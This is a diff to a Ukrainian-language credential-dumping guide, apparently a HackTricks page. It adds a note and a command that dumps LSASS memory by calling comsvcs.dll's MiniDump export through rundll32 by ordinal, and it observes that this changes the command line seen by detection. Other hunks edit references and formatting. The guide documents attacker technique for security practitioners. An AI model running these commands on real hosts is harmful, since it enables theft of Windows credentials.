@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Ви можете автоматизувати цей процес за допомогою** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Виклик за порядковим номером:** `rundll32.exe` може викликати той самий експорт `comsvcs.dll` як `#+000024`, а не називати `MiniDump`. У наведеному випадку `tasklist` і `find` визначили PID LSASS. Це змінює командний рядок, а не права доступу, потрібні для створення дампа LSASS. Файл виводу не обов’язково має розширення `.dmp`.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Створення дампа lsass за допомогою диспетчера завдань**
 
 1. Клацніть правою кнопкою миші панель завдань і виберіть «Диспетчер завдань»
@@ -559,9 +565,6 @@ NCryptSignHash(...)
 - Створюйте сповіщення про **дампи пам’яті Chrome** або підозрілий доступ до пам’яті між процесами.
 - Розслідуйте випадки повторного появлення запитів на **PIN-код відновлення Google Password Manager** або неочікуваного повторного налаштування.
 - Пам’ятайте, що WebAuthn **`signCount`** часто не допомагає для синхронізованих ключів доступу, оскільки може залишатися незмінним, тож класичне виявлення клонів ненадійне.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
 - [1] [Unit 42 – Розслідування багаторічних непомічених операцій проти важливих секторів](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -581,5 +584,5 @@ NCryptSignHash(...)
 - [15] [Microsoft Learn: захист облікових даних і керування ними](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz — підтримувані вхідні дані та короткий посібник](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf — HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [18] [0xdf — HTB: Контрольна точка](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 — QUIC і Covert: нові RAT-програми на базі HTTP/3 націлені на уряди країн Південно-Східної Азії](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
